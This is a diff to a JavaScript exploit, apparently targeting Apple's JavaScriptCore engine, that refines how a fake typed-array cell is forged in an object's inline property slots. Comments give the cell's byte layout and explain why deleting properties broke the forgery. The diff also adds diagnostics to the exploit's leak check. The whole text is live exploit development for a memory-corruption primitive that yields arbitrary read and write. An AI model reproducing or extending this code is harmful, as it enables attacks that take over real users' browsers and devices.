@@ -234,7 +234,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-6";
+const REVISION = "slopkit-core-7";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -792,18 +792,31 @@ function buildFakeHost() {
   targetView[0] = 0xa5;
   lengthWord = { keep: 0x51515151 };
 
+  // run50: the fake cell is the 0x20-byte record that the clone's confused
+  // slot points at (fakeAddress = host + 0x10, i.e. the object's first inline
+  // property slot). It has to be byte-exact AND stay put.
+  //
+  // The previous shape built SIX properties and `delete`d q1/q4/q5. Deleting
+  // a non-last property reifies the object to dictionary mode, and
+  // reification copies the values into a butterfly and clears the inline
+  // slots. The fake cell lives in exactly those inline slots, so its
+  // m_vector and m_length read back as 0 -- every index is out of bounds,
+  // candidate[i] is undefined, and that is the 0x30 zero bytes
+  // (`zero-header-miss`). Not a GC lottery: it happens on every attempt.
+  //
+  // Four plain properties, no deletes, stay in fast-mode inline storage, and
+  // JSC's GC does not move objects, so the record holds still:
+  //   +0x00 q0  JSCell header (structureID 0x4250, type 0x28, flags 0x06)
+  //   +0x08 q1  butterfly word -- unused by typed arrays
+  //   +0x10 q2  m_vector = rwView's cell, so the first read returns the
+  //             genuine Uint8Array header and supplies the real structureID
+  //   +0x18 q3  m_length -- a pointer-sized value, always >= CELL_BYTES
   fakeHost = {
     q0: encodedHeaderNumber(),
     q1: 1.1,
     q2: rwView,
     q3: lengthWord,
-    q4: 2.2,
-    q5: 3.3,
   };
-
-  delete fakeHost.q1;
-  delete fakeHost.q4;
-  delete fakeHost.q5;
 
   if (
     !Number.isFinite(fakeHost.q0) ||
@@ -1093,6 +1106,8 @@ function loadHistoryCritical() {
             `-eq-view=${candidate === rwView}` +
             `-eq-target=${candidate === targetHolder}` +
             `-v0=${typeof candidate[0]}` +
+            `-bpe=${candidate.BYTES_PER_ELEMENT}` +
+            `-tag=${({}).toString.call(candidate)}` +
             `-host=${fakeHost === null ? "null" : "ok"}` +
             `-host-q2=${fakeHost !== null && fakeHost.q2 === rwView}` +
             `-host-q3=${fakeHost !== null && fakeHost.q3 === lengthWord}`,
